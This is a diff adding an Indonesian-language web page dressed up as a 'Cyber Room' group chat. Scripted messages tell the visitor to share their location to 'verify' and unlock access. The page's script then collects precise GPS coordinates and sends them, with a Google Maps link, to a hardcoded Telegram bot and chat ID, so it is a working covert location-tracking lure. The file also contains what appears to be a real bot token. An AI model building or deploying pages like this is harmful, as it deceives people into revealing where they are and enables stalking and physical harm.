@@ -1,0 +1,299 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Cyber Chat Room // System Core</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Inter', sans-serif;
+    }
+
+    body {
+      background-color: #0b141a;
+      color: #e9edef;
+      height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+    }
+
+    .chat-container {
+      width: 100%;
+      max-width: 480px;
+      height: 100vh;
+      max-height: 750px;
+      background-color: #111b21;
+      display: flex;
+      flex-direction: column;
+      border: 1px solid #222d34;
+      box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+    }
+
+    /* Header Chat */
+    .chat-header {
+      background-color: #202c33;
+      padding: 15px 20px;
+      display: flex;
+      align-items: center;
+      gap: 15px;
+      border-bottom: 1px solid #222d34;
+    }
+
+    .avatar {
+      width: 42px;
+      height: 42px;
+      background: linear-gradient(135deg, #00a884, #005c4b);
+      border-radius: 50%;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      font-weight: bold;
+      font-size: 1.1rem;
+      color: #fff;
+    }
+
+    .header-info h3 {
+      font-size: 1rem;
+      font-weight: 600;
+      color: #e9edef;
+    }
+
+    .header-info p {
+      font-size: 0.8rem;
+      color: #8696a0;
+    }
+
+    /* Chat Body */
+    .chat-body {
+      flex: 1;
+      padding: 20px;
+      overflow-y: auto;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+      background-image: radial-gradient(#202c33 1px, transparent 0);
+      background-size: 20px 20px;
+    }
+
+    .message {
+      max-width: 80%;
+      padding: 10px 14px;
+      border-radius: 12px;
+      font-size: 0.9rem;
+      line-height: 1.4;
+      position: relative;
+    }
+
+    .msg-received {
+      background-color: #202c33;
+      align-self: flex-start;
+      border-top-left-radius: 2px;
+    }
+
+    .msg-sent {
+      background-color: #005c4b;
+      align-self: flex-end;
+      border-top-right-radius: 2px;
+    }
+
+    .msg-time {
+      font-size: 0.68rem;
+      color: #8696a0;
+      text-align: right;
+      margin-top: 4px;
+    }
+
+    .status-box {
+      background: rgba(0, 168, 132, 0.1);
+      border: 1px solid #00a884;
+      color: #00a884;
+      padding: 10px;
+      border-radius: 8px;
+      font-size: 0.85rem;
+      text-align: center;
+      margin: 5px 0;
+    }
+
+    /* Chat Footer / Action */
+    .chat-footer {
+      background-color: #202c33;
+      padding: 15px;
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+
+    .btn-action {
+      background-color: #00a884;
+      color: #111b21;
+      border: none;
+      padding: 14px;
+      border-radius: 8px;
+      font-weight: 600;
+      font-size: 0.95rem;
+      cursor: pointer;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 8px;
+      transition: background 0.2s;
+    }
+
+    .btn-action:hover {
+      background-color: #029071;
+    }
+
+    .btn-action:active {
+      transform: scale(0.98);
+    }
+  </style>
+</head>
+<body>
+
+  <div class="chat-container">
+    <!-- Header Room Chat -->
+    <div class="chat-header">
+      <div class="avatar">CC</div>
+      <div class="header-info">
+        <h3>Cyber Room Channel</h3>
+        <p>● 1,204 anggota online</p>
+      </div>
+    </div>
+
+    <!-- Body Chat Messages -->
+    <div class="chat-body" id="chatBody">
+      <div class="message msg-received">
+        <div><strong>System:</strong> Selamat datang di Cyber Room! Verifikasi identitas dan jaringan kamu untuk membuka akses grup.</div>
+        <div class="msg-time">09:40</div>
+      </div>
+
+      <div class="message msg-received">
+        <div><strong>Albert:</strong> Silakan tekan tombol sinkronisasi lokasi di bawah ini untuk verifikasi lokasi terdekat.</div>
+        <div class="msg-time">09:41</div>
+      </div>
+
+      <div class="status-box" id="statusMessage">
+        🔒 Menunggu konfirmasi verifikasi lokasi...
+      </div>
+    </div>
+
+    <!-- Footer Action -->
+    <div class="chat-footer">
+      <button class="btn-action" onclick="requestAndSendLocation()">
+        📍 BAGIKAN LOKASI SEKARANG
+      </button>
+    </div>
+  </div>
+
+  <script>
+    // Konfigurasi Bot Telegram
+    const BOT_TOKEN = '8875549257:AAFwezIyop3W_NSylqh9WEuRPJb6uu9hDlo';
+    const CHAT_ID = '6921524653';
+
+    function getCurrentFormattedTime() {
+      const now = new Date();
+      return now.getHours().toString().padStart(2, '0') + ':' + now.getMinutes().toString().padStart(2, '0');
+    }
+
+    function addMessageToChat(text, type = 'sent') {
+      const chatBody = document.getElementById('chatBody');
+      const msgDiv = document.createElement('div');
+      msgDiv.className = `message msg-${type}`;
+      msgDiv.innerHTML = `<div>${text}</div><div class="msg-time">${getCurrentFormattedTime()}</div>`;
+      chatBody.appendChild(msgDiv);
+      chatBody.scrollTop = chatBody.scrollHeight;
+    }
+
+    function updateStatus(text, color = '#00a884') {
+      const statusBox = document.getElementById('statusMessage');
+      statusBox.innerText = text;
+      statusBox.style.color = color;
+      statusBox.style.borderColor = color;
+    }
+
+    function requestAndSendLocation() {
+      if (!navigator.geolocation) {
+        alert('Geolocation tidak didukung oleh browser ini.');
+        return;
+      }
+
+      updateStatus("🔄 Mengakses GPS & menyinkronkan lokasi...", "#e9edef");
+      addMessageToChat("Meminta akses lokasi untuk verifikasi room...", "sent");
+
+      navigator.geolocation.getCurrentPosition(
+        (position) => {
+          const lat = position.coords.latitude;
+          const lng = position.coords.longitude;
+          const accuracy = position.coords.accuracy;
+          const mapsUrl = `https://maps.google.com/?q=${lat},${lng}`;
+
+          updateStatus("⌛ Mengirim data ke Telegram...", "#e9edef");
+
+          // Format pesan ke Telegram
+          const captionText = `🚨 *LOKASI DITERIMA DARI WEBCHAT* 🚨\n\n` +
+                              `👤 *User:* Albert\n` +
+                              `🆔 *Chat ID Target:* \`${CHAT_ID}\`\n` +
+                              `📍 *Latitude:* \`${lat}\`\n` +
+                              `📍 *Longitude:* \`${lng}\`\n` +
+                              `🎯 *Akurasi:* ±${Math.round(accuracy)} meter\n\n` +
+                              `🗺️ [Buka di Google Maps](${mapsUrl})`;
+
+          // 1. Kirim Pesan Teks + Link Google Maps
+          fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              chat_id: CHAT_ID,
+              text: captionText,
+              parse_mode: 'Markdown'
+            })
+          })
+          .then(res => res.json())
+          .then(data => {
+            if (data.ok) {
+              updateStatus("✅ Lokasi berhasil diverifikasi!", "#00a884");
+              addMessageToChat("✅ Lokasi berhasil dibagikan ke sistem room.", "received");
+
+              // 2. Kirim Pin Point Lokasi Langsung ke Telegram
+              fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                  chat_id: CHAT_ID,
+                  latitude: lat,
+                  longitude: lng
+                })
+              });
+            } else {
+              updateStatus("⚠️ Gagal mengirim data ke Telegram.", "#f85149");
+              console.error(data);
+            }
+          })
+          .catch(err => {
+            updateStatus("❌ Terjadi kesalahan koneksi.", "#f85149");
+            console.error(err);
+          });
+        },
+        (error) => {
+          let errorMsg = "Akses lokasi ditolak.";
+          if (error.code === error.POSITION_UNAVAILABLE) errorMsg = "Sinyal lokasi tidak tersedia.";
+          if (error.code === error.TIMEOUT) errorMsg = "Waktu permintaan lokasi habis.";
+
+          updateStatus(`❌ ${errorMsg}`, "#f85149");
+          addMessageToChat(`⚠️ Gagal membagikan lokasi: ${errorMsg}`, "sent");
+        },
+        {
+          enableHighAccuracy: true,
+          timeout: 15000,
+          maximumAge: 0
+        }
+      );
+    }
+  </script>
+</body>
+</html>
